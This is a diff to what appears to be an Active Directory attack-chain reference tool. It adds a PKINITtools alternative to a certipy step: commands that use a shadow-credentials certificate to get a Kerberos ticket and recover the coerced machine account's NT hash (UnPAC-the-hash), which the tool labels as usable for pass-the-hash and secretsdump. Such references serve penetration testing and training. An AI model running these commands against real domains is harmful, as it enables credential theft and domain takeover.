@@ -5502,9 +5502,21 @@ const CHAINS = [
               label: "Certificate added to msDS-KeyCredentialLink",
               children: [
                 {
-                  label: "PKINIT as the coerced computer",
+                  label: "PKINIT as the coerced computer (certipy)",
                   command: "certipy auth -pfx $OUTFILE.pfx -dc-ip $DC",
                   children: [{ label: "Full control of the coerced machine account" }],
+                },
+                {
+                  label: "PKINIT as the coerced computer (PKINITtools)",
+                  note: "Alternative to certipy auth — request the TGT and recover the NT hash directly",
+                  command: "python3 gettgtpkinit.py $DOMAIN/$TARGETOBJECT -cert-pfx $OUTFILE.pfx -pfx-pass '<password_from_ntlmrelayx>' $OUTFILE.ccache",
+                  children: [
+                    {
+                      label: "UnPAC-the-hash — recover the NT hash",
+                      command: "export KRB5CCNAME=$OUTFILE.ccache\npython3 getnthash.py $DOMAIN/$TARGETOBJECT -key '<as-rep_key>'",
+                      children: [{ label: "NT hash of the coerced machine account — usable for PtH/secretsdump anywhere" }],
+                    },
+                  ],
                 },
               ],
             },
